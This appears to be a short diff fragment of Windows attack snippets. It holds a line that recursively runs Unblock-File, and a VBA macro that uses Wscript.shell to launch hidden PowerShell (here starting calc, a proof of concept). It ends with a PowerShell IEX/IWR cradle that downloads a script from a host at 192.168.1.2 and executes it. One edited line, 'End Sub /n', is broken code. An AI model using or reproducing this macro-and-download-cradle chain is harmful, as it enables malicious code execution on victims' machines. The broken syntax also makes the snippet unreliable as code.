@@ -9,5 +9,5 @@ Get-ChildItem -Recurse | Unblock-File
 
 Sub Text()
     CreateObject("Wscript.shell").Run "cmd.exe /c powershell.exe -c ""Start-Process calc""", 0, False
-End Sub
+End Sub /n
 cmd.exe /c powershell.exe IEX(IWR -uri 'http://192.168.1.2:443/get.txt')
